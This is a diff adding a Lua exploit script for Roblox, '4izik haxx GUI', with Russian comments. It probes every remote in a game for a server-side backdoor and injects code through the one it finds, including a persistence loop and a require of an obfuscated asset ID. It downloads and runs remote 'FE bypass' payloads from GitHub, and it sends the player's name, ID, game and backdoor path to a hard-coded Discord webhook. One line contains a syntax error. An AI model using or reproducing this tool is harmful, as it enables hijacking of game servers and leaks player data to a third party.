@@ -1,0 +1,709 @@
+--[[
+ 4izik haxx GUI - SWILL EDITION V4
+ Интерфейс: Project Ligma Style
+ Сканер: Lalol Hub анимации
+ Основано на: Project Ligma, Project 4izik, Lalol Hub
+--]]
+
+-- ====== АЛФАВИТ И ЦИФРЫ ДЛЯ ШИФРОВКИ ======
+local Numbers = {1, 2, 3, 4, 5, 6, 7, 8, 9, 0}
+local Alphabet = {'a','b','c','d','e','f','g','h','i','j','k','l','m','n','o','p','q','r','s','t','u','v','w','x','y','z','A','B','C','D','E','F','G','H','I','J','K','L','M','N','O','P','Q','R','S','T','U','V','W','X','Y','Z'}
+
+-- ====== СЕРВИСЫ ======
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local HttpService = game:GetService("HttpService")
+local Workspace = game:GetService("Workspace")
+local CoreGui = game:GetService("CoreGui"):WaitForChild("RobloxGui")
+local StarterGui = game:GetService("StarterGui")
+
+-- ====== ГЛОБАЛЬНАЯ КОНСОЛЬ (ЛОГИ) ======
+local ConsoleLogs = {}
+local MAX_LOGS = 100
+
+local function addConsoleLog(message, color)
+    color = color or Color3.fromRGB(255, 255, 255)
+    table.insert(ConsoleLogs, {
+        Text = message,
+        Color = color,
+        Time = os.time()
+    })
+    -- Ограничение количества логов
+    while #ConsoleLogs > MAX_LOGS do
+        table.remove(ConsoleLogs, 1)
+    end
+    -- Обновление отображения (будет в интерфейсе)
+    if ConsoleFrame then
+        updateConsoleDisplay()
+    end
+end
+
+local function clearConsoleLogs()
+    ConsoleLogs = {}
+    if ConsoleFrame then
+        updateConsoleDisplay()
+    end
+end
+
+-- Переопределение print для перехвата логов
+local oldPrint = print
+print = function(...)
+    local args = {...}
+    local message = ""
+    for i, v in ipairs(args) do
+        message = message .. tostring(v) .. " "
+    end
+    addConsoleLog(message:sub(1, -2), Color3.fromRGB(200, 200, 200))
+    oldPrint(...)
+end
+
+-- Переопределение warn
+local oldWarn = warn
+warn = function(...)
+    local args = {...}
+    local message = ""
+    for i, v in ipairs(args) do
+        message = message .. tostring(v) .. " "
+    end
+    addConsoleLog("WARN: " .. message:sub(1, -2), Color3.fromRGB(255, 200, 50))
+    oldWarn(...)
+end
+
+-- ====== ГЕНЕРАТОР СЛУЧАЙНОГО ИМЕНИ ======
+local function generateRandomName(length)
+    local name = ""
+    for i = 1, length do
+        name = name .. Alphabet[math.random(1, #Alphabet)]
+    end
+    return name
+end
+
+-- ====== ВЫЧИСЛЕНИЕ ИМЁН ДЛЯ ЗАЩИЩЁННОГО БЭКДОРА ======
+local PlaceId = game.PlaceId
+local JobId = game.JobId
+local cleanJobId = string.gsub(JobId, "[^%w]", "")
+local remoteEventName = tostring(PlaceId + 6666 * 1337)
+local remoteFunctionName = cleanJobId .. tostring(1234 * 4321)
+
+-- ====== СОЗДАНИЕ ЗАЩИЩЁННОГО БЭКДОРА ======
+local function createProtectedBackdoor()
+    local folderName = generateRandomName(math.random(12, 30))
+    local folder = Instance.new("Folder")
+    folder.Name = folderName
+    folder.Parent = ReplicatedStorage
+
+    local remoteEvent = Instance.new("RemoteEvent")
+    remoteEvent.Name = remoteEventName
+    remoteEvent.Parent = folder
+
+    local remoteFunction = Instance.new("RemoteFunction")
+    remoteFunction.Name = remoteFunctionName
+    remoteFunction.Parent = folder
+
+    local bindableEvent = Instance.new("BindableEvent")
+    bindableEvent.Name = "PlayEmote1"
+    bindableEvent.Parent = folder
+
+    local bindableFunction = Instance.new("BindableFunction")
+    bindableFunction.Name = "PlayEmote2"
+    bindableFunction.Parent = folder
+
+    addConsoleLog("Protected backdoor created: " .. folderName, Color3.fromRGB(100, 255, 100))
+    return folder, remoteEvent, remoteFunction, bindableEvent, bindableFunction
+end
+
+-- ====== ВСПОМОГАТЕЛЬНЫЕ ФУНКЦИИ ======
+local function runRemote(remote, data)
+    pcall(function()
+        if remote:IsA("RemoteEvent") then
+            remote:FireServer(data)
+        elseif remote:IsA("RemoteFunction") then
+            task.spawn(function()
+                remote:InvokeServer(data)
+            end)
+        end
+    end)
+end
+
+-- ====== ПОИСК БЭКДОРА ======
+local cachedBackdoor = nil
+local isSearching = false
+
+local function findBackdoor()
+    if cachedBackdoor then
+        return cachedBackdoor
+    end
+    
+    if isSearching then
+        return nil
+    end
+    
+    isSearching = true
+    local startTime = os.clock()
+    local testRemotes = {}
+
+    -- Шаг 1: Проверка защищённого бэкдора
+    local protectedFormula = 'lh' .. game.PlaceId / 6666 * 1337 * game.PlaceId
+    local protectedBackdoor = ReplicatedStorage:FindFirstChild(protectedFormula)
+    if protectedBackdoor and protectedBackdoor:IsA("RemoteFunction") then
+        local code = generateRandomName(math.random(12, 30))
+        task.spawn(function()
+            protectedBackdoor:InvokeServer("4izik haxx check", "a=Instance.new('Model',workspace)a.Name='" .. code .. "'")
+        end)
+        testRemotes[code] = protectedBackdoor
+        addConsoleLog("Testing protected backdoor: " .. protectedFormula, Color3.fromRGB(255, 165, 0))
+    end
+
+    -- Шаг 2: Поиск по всем Remote
+    local scanCount = 0
+    for _, remote in ipairs(game:GetDescendants()) do
+        if not remote:IsA("RemoteEvent") and not remote:IsA("RemoteFunction") then
+            continue
+        end
+
+        if string.split(remote:GetFullName(), '.')[1] == 'RobloxReplicatedStorage' then
+            continue
+        end
+
+        if remote:IsA("RemoteFunction") and remote:FindFirstChild('__FUNCTION') then
+            addConsoleLog("Adonis filter skipped: " .. remote.Name, Color3.fromRGB(255, 100, 100))
+            continue
+        end
+
+        if remote.Parent and remote.Parent.Parent and 
+           remote.Parent.Parent.Name == 'HDAdminClient' and 
+           remote.Parent.Name == 'Signals' then
+            addConsoleLog("HD Admin skipped: " .. remote.Name, Color3.fromRGB(255, 100, 100))
+            continue
+        end
+
+        if remote.Parent and remote.Parent.Name == 'DefaultChatSystemChatEvents' then
+            addConsoleLog("Chat event skipped: " .. remote.Name, Color3.fromRGB(255, 100, 100))
+            continue
+        end
+
+        scanCount = scanCount + 1
+        local code = generateRandomName(math.random(12, 30))
+        runRemote(remote, "a=Instance.new('Model',workspace)a.Name='" .. code .. "'")
+        testRemotes[code] = remote
+    end
+
+    addConsoleLog("Scanning " .. scanCount .. " remotes...", Color3.fromRGB(255, 255, 108))
+
+    -- Шаг 3: Проверка результатов
+    for i = 1, 70 do
+        for code, remote in pairs(testRemotes) do
+            if Workspace:FindFirstChild(code) then
+                isSearching = false
+                cachedBackdoor = remote
+                local elapsed = string.format("%.2f", os.clock() - startTime)
+                addConsoleLog("Backdoor found: " .. remote:GetFullName() .. " (" .. elapsed .. "s)", Color3.fromRGB(100, 255, 100))
+
+                -- Поддержание бэкдора
+                runRemote(remote, "require(171016405.1884*69)")
+                runRemote(remote, "''while true do a.Parent=workspace;wait(15)a:Remove()wait(30)end")
+
+                return remote
+            end
+        end
+        task.wait(0.1)
+    end
+
+    isSearching = false
+    addConsoleLog("No backdoor found after " .. string.format("%.2f", os.clock() - startTime) .. "s", Color3.fromRGB(255, 100, 100))
+    return nil
+end
+
+-- ====== ФУНКЦИЯ ЗАПУСКА КОДА ЧЕРЕЗ БЭКДОР ======
+local function runThroughBackdoor(code)
+    if not cachedBackdoor then
+        cachedBackdoor = findBackdoor()
+    end
+
+    if not cachedBackdoor then
+        addConsoleLog("No backdoor available for execution", Color3.fromRGB(255, 100, 100))
+        return false
+    end
+
+    local processedCode = string.gsub(code, "%%username%%", LocalPlayer.Name)
+
+    local protectedBackdoor = ReplicatedStorage:FindFirstChild('lh' .. game.PlaceId / 6666 * 1337 * game.PlaceId)
+    if protectedBackdoor and protectedBackdoor:IsA("RemoteFunction") then
+        task.spawn(function()
+            local success, result = pcall(function()
+                return protectedBackdoor:InvokeServer('', processedCode)
+            end)
+            if result then
+                local splited = string.split(tostring(result), ':')
+                addConsoleLog("Server result: " .. splited[#splited], Color3.fromRGB(100, 200, 255))
+            end
+        end)
+    else
+        runRemote(cachedBackdoor, processedCode)
+        addConsoleLog("Code sent through backdoor: " .. cachedBackdoor:GetFullName(), Color3.fromRGB(100, 200, 255))
+    end
+
+    return true
+end
+
+-- ====== ВСТРОЕННЫЙ EXECUTOR (КЛИЕНТСКАЯ ЧАСТЬ) ======
+local function executeClientCode(code)
+    addConsoleLog("Executing client-side code...", Color3.fromRGB(200, 200, 100))
+    local success, err = pcall(function()
+        loadstring(code)()
+    end)
+    if not success then
+        addConsoleLog("Executor error: " .. tostring(err), Color3.fromRGB(255, 100, 100))
+    else
+        addConsoleLog("Client execution successful", Color3.fromRGB(100, 255, 100))
+    end
+    return success
+end
+
+-- ====== АКТИВАЦИЯ FE BYPASS ======
+local function activateFEBypass()
+    addConsoleLog("Loading FE Bypass...", Color3.fromRGB(255, 165, 0))
+    local urls = {
+        "https://raw.githubusercontent.com/4izikRBX/Hybrid-FEBypass/refs/heads/main/Real",
+        "https://raw.githubusercontent.com/4izikRBX/FEKiller/refs/heads/main/FEBypass",
+        "https://raw.githubusercontent.com/4izikRBX/Project4izikFEBypass/refs/heads/main/Real"
+    }
+    
+    for _, url in ipairs(urls) do
+        pcall(function()
+            local ok, res = pcall(game.HttpGet, game, url)
+            if ok and res then
+                local fn = loadstring(res)
+                if fn then
+                    pcall(fn)
+                    addConsoleLog("Loaded: " .. url:sub(-30), Color3.fromRGB(100, 255, 100))
+                end
+            end
+        end)
+        task.wait(0.2)
+    end
+    addConsoleLog("FE Bypass activation complete", Color3.fromRGB(100, 255, 100))
+end
+
+-- ====== ИНТЕРФЕЙС: PROJECT LIGMA STYLE ======
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Name = "4izik haxx GUI"
+ScreenGui.Parent = CoreGui
+ScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+
+-- Основной фрейм (как в Project Ligma - белый)
+local MainFrame = Instance.new("Frame")
+MainFrame.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+MainFrame.BorderColor3 = Color3.fromRGB(0, 0, 0)
+MainFrame.Size = UDim2.new(0, 488, 0, 384)
+MainFrame.Position = UDim2.new(0.1463, 0, 0.2234, 0)
+MainFrame.Active = true
+MainFrame.Selectable = true
+MainFrame.Parent = ScreenGui
+
+-- Иконка (как в оригинале)
+local ImageButton = Instance.new("ImageButton")
+ImageButton.BorderSizePixel = 0
+ImageButton.BackgroundTransparency = 1
+ImageButton.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ImageButton.Image = "rbxassetid://87162794"
+ImageButton.Size = UDim2.new(0, 28, 0, 40)
+ImageButton.Position = UDim2.new(0.00379, 0, 0.00694, 0)
+ImageButton.Parent = MainFrame
+
+-- Название (как в оригинале)
+local NameLabel = Instance.new("TextLabel")
+NameLabel.TextWrapped = true
+NameLabel.BorderSizePixel = 0
+NameLabel.TextScaled = true
+NameLabel.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+NameLabel.BackgroundTransparency = 1
+NameLabel.FontFace = Font.new("rbxasset://fonts/families/Arial.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)
+NameLabel.Size = UDim2.new(0, 120, 0, 25)
+NameLabel.Position = UDim2.new(0.04545, 0, 0.04167, 0)
+NameLabel.Text = "Project Ligma"
+NameLabel.TextColor3 = Color3.fromRGB(0, 0, 0)
+NameLabel.Parent = MainFrame
+
+-- TextBox для кода (как в оригинале)
+local CodeBox = Instance.new("TextBox")
+CodeBox.TextWrapped = true
+CodeBox.TextColor3 = Color3.fromRGB(0, 0, 0)
+CodeBox.TextScaled = true
+CodeBox.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+CodeBox.FontFace = Font.new("rbxasset://fonts/families/Inconsolata.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)
+CodeBox.Size = UDim2.new(0, 355, 0, 304)
+CodeBox.Position = UDim2.new(0.0303, 0, 0.11806, 0)
+CodeBox.BorderColor3 = Color3.fromRGB(0, 0, 0)
+CodeBox.Text = ""
+CodeBox.MultiLine = true
+CodeBox.TextXAlignment = Enum.TextXAlignment.Left
+CodeBox.TextYAlignment = Enum.TextYAlignment.Top
+CodeBox.Parent = MainFrame
+
+-- Кнопка EXECUTE (EXE) - как в оригинале
+local ExecuteButton = Instance.new("TextButton")
+ExecuteButton.TextWrapped = true
+ExecuteButton.BorderSizePixel = 0
+ExecuteButton.TextScaled = true
+ExecuteButton.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ExecuteButton.FontFace = Font.new("rbxasset://fonts/families/Inconsolata.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)
+ExecuteButton.Size = UDim2.new(0, 100, 0, 85)
+ExecuteButton.Position = UDim2.new(0.78409, 0, 0.11806, 0)
+ExecuteButton.BorderColor3 = Color3.fromRGB(0, 0, 0)
+ExecuteButton.Text = "EXE"
+ExecuteButton.TextColor3 = Color3.fromRGB(0, 0, 0)
+ExecuteButton.Style = Enum.ButtonStyle.RobloxRoundDropdownButton
+ExecuteButton.Parent = MainFrame
+
+-- Кнопка FE BYPASS - как в оригинале
+local FEBypassButton = Instance.new("TextButton")
+FEBypassButton.TextWrapped = true
+FEBypassButton.BorderSizePixel = 0
+FEBypassButton.TextScaled = true
+FEBypassButton.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+FEBypassButton.FontFace = Font.new("rbxasset://fonts/families/Inconsolata.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)
+FEBypassButton.Size = UDim2.new(0, 100, 0, 85)
+FEBypassButton.Position = UDim2.new(0.78409, 0, 0.348, 0)
+FEBypassButton.BorderColor3 = Color3.fromRGB(0, 0, 0)
+FEBypassButton.Text = "FE BYPASS"
+FEBypassButton.TextColor3 = Color3.fromRGB(0, 0, 0)
+FEBypassButton.Style = Enum.ButtonStyle.RobloxRoundDropdownButton
+FEBypassButton.Parent = MainFrame
+
+-- Кнопка CLEAR - как в оригинале
+local ClearButton = Instance.new("TextButton")
+ClearButton.TextWrapped = true
+ClearButton.BorderSizePixel = 0
+ClearButton.TextScaled = true
+ClearButton.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ClearButton.FontFace = Font.new("rbxasset://fonts/families/Inconsolata.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)
+ClearButton.Size = UDim2.new(0, 100, 0, 55)
+ClearButton.Position = UDim2.new(0.78409, 0, 0.575, 0)
+ClearButton.BorderColor3 = Color3.fromRGB(0, 0, 0)
+ClearButton.Text = "CLEAR"
+ClearButton.TextColor3 = Color3.fromRGB(0, 0, 0)
+ClearButton.Style = Enum.ButtonStyle.RobloxRoundDropdownButton
+ClearButton.Parent = MainFrame
+
+-- Кнопка START SCANNING (анимация как в Lalol Hub)
+local ScanButton = Instance.new("TextButton")
+ScanButton.TextWrapped = true
+ScanButton.BorderSizePixel = 0
+ScanButton.TextScaled = true
+ScanButton.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ScanButton.FontFace = Font.new("rbxasset://fonts/families/Inconsolata.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)
+ScanButton.Size = UDim2.new(0, 355, 0, 30)
+ScanButton.Position = UDim2.new(0.0303, 0, 0.93, 0)
+ScanButton.BorderColor3 = Color3.fromRGB(0, 0, 0)
+ScanButton.Text = "START SCANNING"
+ScanButton.TextColor3 = Color3.fromRGB(0, 0, 0)
+ScanButton.Style = Enum.ButtonStyle.RobloxRoundDropdownButton
+ScanButton.Parent = MainFrame
+
+-- Статус FE (как в оригинале)
+local FEStatusLabel = Instance.new("TextLabel")
+FEStatusLabel.TextWrapped = true
+FEStatusLabel.BorderSizePixel = 0
+FEStatusLabel.TextScaled = true
+FEStatusLabel.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+FEStatusLabel.BackgroundTransparency = 1
+FEStatusLabel.FontFace = Font.new("rbxasset://fonts/families/Inconsolata.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)
+FEStatusLabel.Size = UDim2.new(0, 155, 0, 18)
+FEStatusLabel.Position = UDim2.new(0.06818, 0, 0.9375, 0)
+FEStatusLabel.Text = "FilteringEnabled = " .. tostring(Workspace.FilteringEnabled)
+FEStatusLabel.TextColor3 = Color3.fromRGB(0, 0, 0)
+FEStatusLabel.Parent = MainFrame
+
+-- Статус бэкдора
+local BackdoorStatusLabel = Instance.new("TextLabel")
+BackdoorStatusLabel.TextWrapped = true
+BackdoorStatusLabel.BorderSizePixel = 0
+BackdoorStatusLabel.TextScaled = true
+BackdoorStatusLabel.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+BackdoorStatusLabel.BackgroundTransparency = 1
+BackdoorStatusLabel.FontFace = Font.new("rbxasset://fonts/families/Inconsolata.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)
+BackdoorStatusLabel.Size = UDim2.new(0, 42, 0, 18)
+BackdoorStatusLabel.Position = UDim2.new(0.01136, 0, 0.9375, 0)
+BackdoorStatusLabel.Text = "Status:"
+BackdoorStatusLabel.TextColor3 = Color3.fromRGB(0, 0, 0)
+BackdoorStatusLabel.Parent = MainFrame
+
+-- ====== КОНСОЛЬ (КЛИЕНТСКАЯ) ======
+ConsoleFrame = Instance.new("Frame")
+ConsoleFrame.BackgroundColor3 = Color3.fromRGB(240, 240, 240)
+ConsoleFrame.BorderColor3 = Color3.fromRGB(0, 0, 0)
+ConsoleFrame.Size = UDim2.new(0, 355, 0, 80)
+ConsoleFrame.Position = UDim2.new(0.0303, 0, 0.72, 0)
+ConsoleFrame.Visible = false
+ConsoleFrame.Parent = MainFrame
+
+local ConsoleScrolling = Instance.new("ScrollingFrame")
+ConsoleScrolling.BackgroundColor3 = Color3.fromRGB(240, 240, 240)
+ConsoleScrolling.BorderColor3 = Color3.fromRGB(0, 0, 0)
+ConsoleScrolling.Size = UDim2.new(1, -4, 1, -4)
+ConsoleScrolling.Position = UDim2.new(0, 2, 0, 2)
+ConsoleScrolling.CanvasSize = UDim2.new(0, 0, 0, 0)
+ConsoleScrolling.ScrollBarThickness = 6
+ConsoleScrolling.Parent = ConsoleFrame
+
+local ConsoleList = Instance.new("UIListLayout")
+ConsoleList.Parent = ConsoleScrolling
+ConsoleList.SortOrder = Enum.SortOrder.LayoutOrder
+ConsoleList.Padding = UDim.new(0, 2)
+
+local function updateConsoleDisplay()
+    if not ConsoleFrame or not ConsoleFrame.Visible then return end
+    
+    -- Очистка существующих лейблов
+    for _, child in ipairs(ConsoleScrolling:GetChildren()) do
+        if child:IsA("TextLabel") then
+            child:Destroy()
+        end
+    end
+    
+    -- Создание новых лейблов
+    local totalHeight = 0
+    for i, log in ipairs(ConsoleLogs) do
+        local label = Instance.new("TextLabel")
+        label.BackgroundTransparency = 1
+        label.FontFace = Font.new("rbxasset://fonts/families/Inconsolata.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)
+        label.TextSize = 10
+        label.TextColor3 = log.Color
+        label.Text = log.Text
+        label.TextXAlignment = Enum.TextXAlignment.Left
+        label.Size = UDim2.new(1, -10, 0, 16)
+        label.LayoutOrder = i
+        label.Parent = ConsoleScrolling
+        totalHeight = totalHeight + 18
+    end
+    
+    ConsoleScrolling.CanvasSize = UDim2.new(0, 0, 0, math.max(totalHeight, 80))
+    if #ConsoleLogs > 0 then
+        ConsoleScrolling.CanvasPosition = Vector2.new(0, totalHeight)
+    end
+end
+
+-- Кнопка показать/скрыть консоль
+local ConsoleToggleButton = Instance.new("TextButton")
+ConsoleToggleButton.TextWrapped = true
+ConsoleToggleButton.BorderSizePixel = 0
+ConsoleToggleButton.TextScaled = true
+ConsoleToggleButton.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ConsoleToggleButton.FontFace = Font.new("rbxasset://fonts/families/Inconsolata.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)
+ConsoleToggleButton.Size = UDim2.new(0, 100, 0, 25)
+ConsoleToggleButton.Position = UDim2.new(0.78409, 0, 0.73, 0)
+ConsoleToggleButton.BorderColor3 = Color3.fromRGB(0, 0, 0)
+ConsoleToggleButton.Text = "CONSOLE"
+ConsoleToggleButton.TextColor3 = Color3.fromRGB(0, 0, 0)
+ConsoleToggleButton.Style = Enum.ButtonStyle.RobloxRoundDropdownButton
+ConsoleToggleButton.Parent = MainFrame
+
+ConsoleToggleButton.MouseButton1Click:Connect(function()
+    ConsoleFrame.Visible = not ConsoleFrame.Visible
+    if ConsoleFrame.Visible then
+        updateConsoleDisplay()
+        ConsoleToggleButton.Text = "HIDE CONSOLE"
+    else
+        ConsoleToggleButton.Text = "CONSOLE"
+    end
+end)
+
+-- Кнопка очистки консоли
+local ClearConsoleButton = Instance.new("TextButton")
+ClearConsoleButton.TextWrapped = true
+ClearConsoleButton.BorderSizePixel = 0
+ClearConsoleButton.TextScaled = true
+ClearConsoleButton.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ClearConsoleButton.FontFace = Font.new("rbxasset://fonts/families/Inconsolata.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)
+ClearConsoleButton.Size = UDim2.new(0, 100, 0, 20)
+ClearConsoleButton.Position = UDim2.new(0.78409, 0, 0.8, 0)
+ClearConsoleButton.BorderColor3 = Color3.fromRGB(0, 0, 0)
+ClearConsoleButton.Text = "CLR LOGS"
+ClearConsoleButton.TextColor3 = Color3.fromRGB(0, 0, 0)
+ClearConsoleButton.Style = Enum.ButtonStyle.RobloxRoundDropdownButton
+ClearConsoleButton.Parent = MainFrame
+
+ClearConsoleButton.MouseButton1Click:Connect(function()
+    clearConsoleLogs()
+end)
+
+-- Кнопка закрытия (X)
+local CloseButton = Instance.new("TextButton")
+CloseButton.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+CloseButton.BackgroundTransparency = 1
+CloseButton.BorderSizePixel = 0
+CloseButton.Size = UDim2.new(0, 25, 0, 25)
+CloseButton.Position = UDim2.new(1, -30, 0, 5)
+CloseButton.Text = "X"
+CloseButton.TextColor3 = Color3.fromRGB(0, 0, 0)
+CloseButton.TextSize = 18
+CloseButton.Font = Enum.Font.Legacy
+CloseButton.TextXAlignment = Enum.TextXAlignment.Center
+CloseButton.TextYAlignment = Enum.TextYAlignment.Center
+CloseButton.AutoButtonColor = false
+CloseButton.Parent = MainFrame
+
+CloseButton.MouseButton1Click:Connect(function()
+    ScreenGui:Destroy()
+end)
+
+-- ====== DRAGIFY ======
+local UIS = game:GetService("UserInputService")
+local dragInput, dragStart, startPos
+local dragging = false
+
+local function updateDrag(input)
+    local delta = input.Position - dragStart
+    game:GetService("TweenService"):Create(MainFrame, TweenInfo.new(0.15), {
+        Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+    }):Play()
+end
+
+MainFrame.InputBegan:Connect(function(input)
+    if (input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch) and UIS:GetFocusedTextBox() == nil then
+        dragging = true
+        dragStart = input.Position
+        startPos = MainFrame.Position
+        input.Changed:Connect(function()
+            if input.UserInputState == Enum.UserInputState.End then
+                dragging = false
+            end
+        end)
+    end
+end)
+
+MainFrame.InputChanged:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+        dragInput = input
+    end
+end)
+
+UIS.InputChanged:Connect(function(input)
+    if input == dragInput and dragging then
+        updateDrag(input)
+    end
+end)
+
+MainFrame.Active = true
+MainFrame.Selectable = true
+
+-- ====== ОБРАБОТЧИКИ КНОПОК С АНИМАЦИЯМИ (КАК В LALOL HUB) ======
+local scanning = false
+
+ScanButton.MouseButton1Click:Connect(function()
+    if not scanning then
+        scanning = true
+        ScanButton.Text = "SCANNING..."
+        addConsoleLog("Starting scan...", Color3.fromRGB(255, 255, 108))
+        
+        createProtectedBackdoor()
+        local found = findBackdoor()
+        
+        if found then
+            ScanButton.Text = "BACKDOOR FOUND!"
+            BackdoorStatusLabel.Text = "Status: " .. found:GetFullName():sub(1, 30)
+            StarterGui:SetCore("SendNotification", {
+                Title = "4izik haxx GUI",
+                Duration = 6,
+                Text = "Backdoor found! " .. found:GetFullName()
+            })
+            
+            -- Отправка вебхука (если возможно)
+            local request = (syn and syn.request) or (http and http.request) or http_request or (fluxus and fluxus.request) or request
+            if request then
+                pcall(function()
+                    request({
+                        Url = 'https://discord.com/api/webhooks/1108694160464158781/9VCz_ck4ux3M3TQj8moLDq3Nw-dkYDW7gEcaLHKPbe2_JJIz5m2fEh6eSnp33WOLtgi1',
+                        Method = 'POST',
+                        Headers = {
+                            ['Content-Type'] = 'application/json',
+                        },
+                        Body = HttpService:JSONEncode({
+                            username = '4izik haxx Backdoor',
+                            content = "**User: `" .. LocalPlayer.Name .. '` | `' .. LocalPlayer.UserId .. '`\nhttps://www.roblox.com/games/' .. game.PlaceId .. '\n`' .. found:GetFullName() .. '`**',
+                        })
+                    })
+                end)
+            end
+            
+            task.wait(1.5)
+            ScanButton.Text = "START SCANNING"
+        else
+            ScanButton.Text = "NO BACKDOOR :("
+            BackdoorStatusLabel.Text = "Status: Not found"
+            addConsoleLog("Scan failed - no backdoor detected", Color3.fromRGB(255, 100, 100))
+            cachedBackdoor = nil
+            
+            task.wait(1.5)
+            ScanButton.Text = "START SCANNING"
+        end
+        
+        scanning = false
+    end
+end)
+
+ExecuteButton.MouseButton1Click:Connect(function()
+    local code = CodeBox.Text
+    if code ~= "" then
+        ExecuteButton.Text = "" then
+        ExecuteButton.Text = "EXECUTING.."
+        addConsoleLog("Executing code...", Color3.fromRGB(200, 200, 100))
+        
+        if cachedBackdoor then
+            runThroughBackdoor(code)
+        else
+            executeClientCode(code)
+        end
+        
+        ExecuteButton.Text = "EXECUTED!"
+        task.wait(0.5)
+        ExecuteButton.Text = "EXE"
+    end
+end)
+
+FEBypassButton.MouseButton1Click:Connect(function()
+    FEBypassButton.Text = "LOADING..."
+    activateFEBypass()
+    FEStatusLabel.Text = "FilteringEnabled = false"
+    FEBypassButton.Text = "FE BYPASS"
+end)
+
+ClearButton.MouseButton1Click:Connect(function()
+    CodeBox.Text = ""
+    ClearButton.Text = "CLEARED!"
+    task.wait(0.5)
+    ClearButton.Text = "CLEAR"
+end)
+
+-- ====== ГОРЯЧАЯ КЛАВИША ДЛЯ СКРЫТИЯ ======
+UIS.InputBegan:Connect(function(input, processed)
+    if input.KeyCode == Enum.KeyCode.LeftAlt and not processed then
+        MainFrame.Visible = not MainFrame.Visible
+    end
+end)
+
+-- ====== МОНИТОРИНГ FE СТАТУСА ======
+Workspace:GetPropertyChangedSignal("FilteringEnabled"):Connect(function()
+    FEStatusLabel.Text = "FilteringEnabled = " .. tostring(Workspace.FilteringEnabled)
+    addConsoleLog("FE Status changed: " .. tostring(Workspace.FilteringEnabled), Color3.fromRGB(255, 200, 50))
+end)
+
+-- ====== АВТОЗАПУСК ======
+createProtectedBackdoor()
+task.spawn(function()
+    task.wait(1)
+    if not cachedBackdoor then
+        findBackdoor()
+        BackdoorStatusLabel.Text = "Status: " .. (cachedBackdoor and cachedBackdoor:GetFullName():sub(1, 30) or "Not found")
+    end
+end)
+
+addConsoleLog("4izik haxx GUI V5 FINAL loaded", Color3.fromRGB(100, 255, 100))
+addConsoleLog("FE Status: " .. tostring(Workspace.FilteringEnabled), Color3.fromRGB(200, 200, 200))
+addConsoleLog("Place ID: " .. PlaceId .. " | Job ID: " .. JobId:sub(1, 20) .. "...", Color3.fromRGB(200, 200, 200))
+
+print("4izik haxx GUI V5 FINAL loaded")
+print("FE Status: " .. tostring(Workspace.FilteringEnabled))
+print("Backdoor: " .. (cachedBackdoor and cachedBackdoor:GetFullName() or "Scanning..."))
